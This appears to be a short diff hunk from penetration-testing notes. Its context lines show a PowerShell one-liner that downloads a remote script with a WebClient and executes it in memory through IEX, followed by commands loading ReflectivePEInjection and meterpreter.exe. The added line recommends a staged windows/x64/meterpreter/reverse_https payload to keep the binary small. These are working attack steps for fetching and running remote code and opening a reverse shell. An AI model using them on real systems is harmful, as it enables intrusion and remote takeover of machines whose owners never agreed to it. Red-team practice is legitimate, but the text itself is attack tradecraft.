@@ -21,3 +21,4 @@ PS C:\Users\pentestuser> $K=new-object net.webclient;IEX $K.downloadstring("http
 PS C:\Users\pentestuser> lhm ReflectivePEInjection; lhm meterpreter.exe|re
 ```
 
+It should be a staged Meterpreter to keep the binary sufficiently small. I usually use `windows/x64/meterpreter/reverse_https`.
